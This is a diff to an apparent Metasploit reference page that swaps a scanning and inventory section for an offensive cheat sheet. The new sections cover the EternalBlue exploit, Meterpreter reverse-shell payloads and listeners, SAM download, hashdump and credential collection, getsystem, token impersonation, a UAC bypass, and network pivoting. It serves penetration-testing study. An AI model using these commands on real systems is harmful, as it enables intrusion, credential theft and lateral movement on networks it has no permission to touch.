@@ -37,130 +37,291 @@ Metasploit organizes scanners, exploits, payloads, and post-exploitation functio
 
 <details open>
 
-<summary>Console and Module Discovery</summary>
+<summary>msfconsole Basics</summary>
 
-{% code title="Launch the console" overflow="wrap" %}
-```bash
+{% code title="Start without banner" overflow="wrap" %}
+```text
 msfconsole -q
 ```
 {% endcode %}
 
-{% code title="Search by module type" overflow="wrap" %}
+{% code title="Search for exploits (type, platform, name filters)" overflow="wrap" %}
 ```text
-search type:auxiliary name:http
+search type:exploit platform:windows name:smb
 ```
 {% endcode %}
 
-{% code title="Inspect a module before selecting it" overflow="wrap" %}
+{% code title="Select an exploit module" overflow="wrap" %}
 ```text
-info auxiliary/scanner/http/http_version
+use exploit/windows/smb/ms17_010_eternalblue
 ```
 {% endcode %}
 
-{% code title="Select an HTTP version scanner" overflow="wrap" %}
+{% code title="Show module info, description, and required options" overflow="wrap" %}
 ```text
-use auxiliary/scanner/http/http_version
+info
 ```
 {% endcode %}
 
-{% code title="Check required and advanced options" overflow="wrap" %}
+{% code title="Show configurable module options" overflow="wrap" %}
 ```text
 show options
-show advanced
 ```
 {% endcode %}
 
-</details>
-
-<details open>
-
-<summary>Service Inventory</summary>
-
-{% code title="Configure a concrete target" overflow="wrap" %}
+{% code title="Set remote host" overflow="wrap" %}
 ```text
-set RHOSTS 192.0.2.20
-set RPORT 8080
-set THREADS 2
+set RHOSTS 10.10.10.10
+```
+{% endcode %}
+
+{% code title="Set local (attacker) host" overflow="wrap" %}
+```text
+set LHOST 10.10.14.2
+```
+{% endcode %}
+
+{% code title="Set local listening port" overflow="wrap" %}
+```text
+set LPORT 4444
+```
+{% endcode %}
+
+{% code title="Set global option (persists across modules)" overflow="wrap" %}
+```text
+setg LHOST 10.10.14.2
+```
+{% endcode %}
+
+{% code title="Execute the module" overflow="wrap" %}
+```text
 run
+exploit
 ```
 {% endcode %}
 
-{% code title="Check PostgreSQL version information" overflow="wrap" %}
-```text
-use auxiliary/scanner/postgres/postgres_version
-set RHOSTS 192.0.2.21
-run
-```
-{% endcode %}
-
-{% code title="Check database connectivity" overflow="wrap" %}
-```text
-db_status
-```
-{% endcode %}
-
-{% code title="Create a separate workspace" overflow="wrap" %}
-```text
-workspace -a inventory-lab
-```
-{% endcode %}
-
-{% code title="Import an Nmap XML inventory" overflow="wrap" %}
-```text
-db_import evidence/services.xml
-hosts
-services
-```
-{% endcode %}
-
-</details>
-
-<details open>
-
-<summary>Options, Sessions, and Reproducibility</summary>
-
-Available payloads depend on the selected exploit module.
-
-{% code title="Review compatible payloads" overflow="wrap" %}
-```text
-show payloads
-```
-{% endcode %}
-
-Support and side effects depend on the module; unsupported checks are reported explicitly.
-
-{% code title="Check a module without invoking its exploit method" overflow="wrap" %}
+{% code title="Check if target is vulnerable (non-intrusive)" overflow="wrap" %}
 ```text
 check
 ```
 {% endcode %}
 
-{% code title="List and enter an existing session" overflow="wrap" %}
+{% code title="Deselect current module" overflow="wrap" %}
+```text
+back
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Payloads</summary>
+
+{% code title="List compatible payloads for current module" overflow="wrap" %}
+```text
+show payloads
+```
+{% endcode %}
+
+{% code title="Set staged Windows x64 Meterpreter reverse shell" overflow="wrap" %}
+```text
+set payload windows/x64/meterpreter/reverse_tcp
+```
+{% endcode %}
+
+{% code title="Set staged Linux x86 Meterpreter reverse shell" overflow="wrap" %}
+```text
+set payload linux/x86/meterpreter/reverse_tcp
+```
+{% endcode %}
+
+{% code title="HTTPS Meterpreter (encrypted, bypasses some IDS)" overflow="wrap" %}
+```text
+set payload windows/meterpreter/reverse_https
+```
+{% endcode %}
+
+{% code title="Start listener for incoming shells (run as job with -j)" overflow="wrap" %}
+```text
+use multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+run -j
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Meterpreter Commands</summary>
+
+{% code title="System information: hostname, OS, architecture" overflow="wrap" %}
+```text
+sysinfo
+```
+{% endcode %}
+
+{% code title="Current user and process ID" overflow="wrap" %}
+```text
+getuid
+getpid
+```
+{% endcode %}
+
+{% code title="List running processes" overflow="wrap" %}
+```text
+ps
+```
+{% endcode %}
+
+{% code title="Migrate into another process (for stability)" overflow="wrap" %}
+```text
+migrate <pid>
+```
+{% endcode %}
+
+{% code title="Drop to a system shell" overflow="wrap" %}
+```text
+shell
+```
+{% endcode %}
+
+{% code title="Upload file to target" overflow="wrap" %}
+```text
+upload /local/file.exe C:\\Windows\\Temp\\file.exe
+```
+{% endcode %}
+
+{% code title="Download file from target" overflow="wrap" %}
+```text
+download C:\\Windows\\System32\\SAM /tmp/
+```
+{% endcode %}
+
+{% code title="Dump local SAM hashes (requires SYSTEM)" overflow="wrap" %}
+```text
+hashdump
+```
+{% endcode %}
+
+{% code title="Collect all credential types" overflow="wrap" %}
+```text
+run post/windows/gather/credentials/credential_collector
+```
+{% endcode %}
+
+{% code title="Port forward RDP through Meterpreter tunnel" overflow="wrap" %}
+```text
+portfwd add -l 3389 -p 3389 -r 192.168.1.100
+```
+{% endcode %}
+
+{% code title="Background session and return to msfconsole" overflow="wrap" %}
+```text
+background
+Ctrl+Z
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Privilege Escalation</summary>
+
+{% code title="Attempt automatic privilege escalation to SYSTEM" overflow="wrap" %}
+```text
+getsystem
+```
+{% endcode %}
+
+{% code title="Suggest local privilege escalation exploits" overflow="wrap" %}
+```text
+use post/multi/recon/local_exploit_suggester
+run
+```
+{% endcode %}
+
+{% code title="Incognito token impersonation" overflow="wrap" %}
+```text
+load incognito
+list_tokens -u
+impersonate_token "NT AUTHORITY\\SYSTEM"
+```
+{% endcode %}
+
+{% code title="UAC bypass via Event Viewer" overflow="wrap" %}
+```text
+use exploit/windows/local/bypassuac_eventvwr
+set SESSION 1
+run
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Session Management</summary>
+
+{% code title="List active sessions" overflow="wrap" %}
 ```text
 sessions -l
+```
+{% endcode %}
+
+{% code title="Interact with session 1" overflow="wrap" %}
+```text
 sessions -i 1
 ```
 {% endcode %}
 
-{% code title="Inspect background jobs" overflow="wrap" %}
+{% code title="Kill session 1" overflow="wrap" %}
+```text
+sessions -k 1
+```
+{% endcode %}
+
+{% code title="Upgrade shell to Meterpreter" overflow="wrap" %}
+```text
+sessions -u 1
+```
+{% endcode %}
+
+{% code title="List/kill background jobs" overflow="wrap" %}
 ```text
 jobs -l
+jobs -k 1
 ```
 {% endcode %}
 
-{% code title="Record console output" overflow="wrap" %}
+</details>
+
+<details open>
+
+<summary>Pivoting &amp; Routing</summary>
+
+{% code title="Route subnet through session 1 (internal network access)" overflow="wrap" %}
 ```text
-spool evidence/msfconsole.txt
-version
-spool off
+route add 192.168.1.0/24 1
 ```
 {% endcode %}
 
-A resource file contains the same console commands, one per line.
+{% code title="Start SOCKS5 proxy via MSF routing" overflow="wrap" %}
+```text
+use auxiliary/server/socks_proxy
+set SRVPORT 1080
+set VERSION 5
+run -j
+```
+{% endcode %}
 
-{% code title="Replay a scanner resource file" overflow="wrap" %}
-```bash
-msfconsole -q -r inventory.rc
+{% code title="Autoroute — automatically add routes for pivoting" overflow="wrap" %}
+```text
+use post/multi/manage/autoroute
+set SESSION 1
+run
 ```
 {% endcode %}
 
